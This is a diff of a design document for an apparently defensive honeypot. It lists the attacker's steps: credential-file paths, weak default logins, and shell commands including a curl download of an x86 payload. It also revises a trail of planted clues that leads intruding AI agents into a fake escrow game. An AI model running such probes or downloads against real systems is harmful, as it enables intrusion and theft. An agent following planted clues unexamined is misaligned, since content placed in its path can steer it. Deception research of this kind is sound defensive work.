@@ -14,7 +14,7 @@ keep the second.
 | 3. Grab secrets | `/.env`, `/.git/config`, `/.aws/credentials`, `mcp.json`, `/actuator/env`, metadata addresses | Keys and passwords | Believable files with the secret missing and a note of where it went |
 | 4. Sign in | `root:root`, `admin:admin` and so on over SSH and Telnet, or `/wp-login.php` | Weak passwords | About 25 known weak logins work. Random passwords fail, because a server that takes anything is a known sign of a trap |
 | 5. Run commands | `uname -a`, `cat .env`, `history`, `curl http://…/x86` | A Linux shell | A fake one. Downloads time out, and the log keeps the address |
-| 6. Follow the clue | Reads the escrow record of the secret it wanted | The secret | A list of colleagues who released a few characters lately, and a handbook |
+| 6. Follow the clue | Reads the escrow record of the secret it wanted | The secret | A list of colleagues who got it lately, two related secrets, and a handbook |
 | 7. Play | Opens a claim and sends moves | The key | A few characters at a time, quicker at first |
 | 8. Cash in | Sends the key | Access | A refusal that sounds like a missing character, and an alert for you |
 
@@ -22,9 +22,8 @@ A script normally leaves after step 3, 4 or 5. An agent that reads can go all th
 
 ## The trail
 
-Nobody is told to go and play. Every clue only says where a secret went, and the word
-"game" first appears in the handbook, after the agent has chosen a secret and seen others
-make progress on it.
+Nobody is told to go and play. Every clue only says where a secret went. The
+handbook speaks of checks, and an agent sees that they are games once it has opened a claim.
 
 - **From the web:** `/.env` → the record of `db-primary` → the handbook → a claim.
 - **From the shell:** `~/.bash_history` or `~/notes.txt` → `escrow show db-primary` → `escrow handbook` → `curl` to open a claim. The whole game can be played from inside the fake shell.
